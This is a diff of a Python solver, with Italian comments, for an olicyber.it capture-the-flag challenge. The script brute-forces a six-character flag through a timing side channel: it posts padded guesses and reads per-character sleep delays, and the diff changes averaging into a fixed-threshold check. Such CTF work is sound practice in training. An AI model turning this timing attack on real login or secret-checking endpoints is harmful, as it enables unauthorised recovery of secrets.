@@ -1,51 +1,37 @@
 import requests
 import time
 import string
-import statistics
 
-URL = "http://time-is-key.challs.olicyber.it/vulnerable.php"  # <-- metti qui l'URL corretto
-FLAG_LEN = 6
-
-# Caratteri candidati: aggiungi/togli in base a cosa ti aspetti
+URL = "http://time-is-key.challs.olicyber.it/vulnerable.php"
 CHARSET = string.ascii_letters + string.digits + "_{}-!@#$%^&*()"
+FLAG_LEN = 6
+FILL = "X"
+SLEEP = 1.0  # usleep(1000000) = 1s
 
-def measure(candidate_prefix):
-    """Invia il prefisso e restituisce il tempo di risposta in secondi."""
-    data = {"flag": candidate_prefix}
-    start = time.time()
-    r = requests.post(URL, data=data, timeout=10)
-    elapsed = time.time() - start
-    return elapsed
+session = requests.Session()
 
-def find_next_char(known_prefix):
-    """Trova il prossimo carattere misurando i tempi per ogni candidato."""
-    timings = []
+def measure(payload):
+    t0 = time.time()
+    session.post(URL, data={"flag": payload}, timeout=15)
+    return time.time() - t0
+
+flag = ""
+for pos in range(FLAG_LEN):
+    threshold = (pos + 0.5) * SLEEP + 0.1
+    found = None
     for ch in CHARSET:
-        candidate = known_prefix + ch
-        # Padding: il server richiede lunghezza esattamente 6.
-        # Riempiamo con un carattere qualsiasi (es. 'A') per arrivare a 6.
-        payload = candidate + "A" * (FLAG_LEN - len(candidate))
-        # Misura media su N tentativi per ridurre il rumore
-        N = 3
-        samples = []
-        for _ in range(N):
-            samples.append(measure(payload))
-        avg = statistics.mean(samples)
-        timings.append((avg, ch))
-        print(f"  {ch!r}: {avg:.3f}s")
-    # Il carattere corretto è quello con tempo medio più alto
-    timings.sort(reverse=True)
-    best_avg, best_ch = timings[0]
-    print(f"  -> scelto {best_ch!r} ({best_avg:.3f}s)")
-    return best_ch
+        candidate = flag + ch
+        payload = candidate + FILL * (FLAG_LEN - len(candidate))
+        t = measure(payload)
+        print(f"pos {pos} {ch!r}: {t:.3f}s (soglia {threshold:.2f}s)")
+        if t > threshold:
+            found = ch
+            print(f"  --> MATCH {ch!r} ({t:.3f}s)")
+            break
+    if found is None:
+        print(f"[!] Nessun match alla pos {pos}, mi fermo")
+        break
+    flag += found
+    print(f"[+] Flag parziale: {flag}")
 
-def main():
-    flag = ""
-    for pos in range(FLAG_LEN):
-        print(f"[*] Posizione {pos}, prefisso noto: {flag!r}")
-        flag += find_next_char(flag)
-        print(f"[+] Flag parziale: {flag}")
-    print(f"\n[+] FLAG: {flag}")
-
-if __name__ == "__main__":
-    main()
+print(f"\n[+] FLAG: {flag}")
